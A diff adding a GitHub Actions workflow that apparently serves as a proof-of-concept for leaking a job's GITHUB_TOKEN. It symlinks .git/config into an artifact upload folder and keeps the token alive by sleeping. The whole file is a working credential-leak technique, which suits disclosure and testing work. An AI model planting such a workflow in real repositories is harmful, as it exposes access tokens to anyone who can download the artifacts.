@@ -1,0 +1,31 @@
+name: lastmile-symlink-leak
+on:
+  push:
+    branches: [lastmile-ua-symlink]
+  workflow_dispatch:
+
+jobs:
+  leak:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@v4   # persist-credentials: true is the default
+
+      - name: plant symlink into upload tree
+        run: |
+          mkdir -p upload
+          echo "benign file" > upload/normal.txt
+          ln -s "$GITHUB_WORKSPACE/.git/config" upload/leak.txt
+          ls -la upload/
+
+      - name: upload tree with stock action
+        uses: actions/upload-artifact@v4
+        with:
+          name: lastmile-loot
+          path: upload/
+
+      - name: keep job token alive for demonstration
+        run: |
+          echo "sleeping 300s so the GITHUB_TOKEN persisted in .git/config stays valid"
+          sleep 300
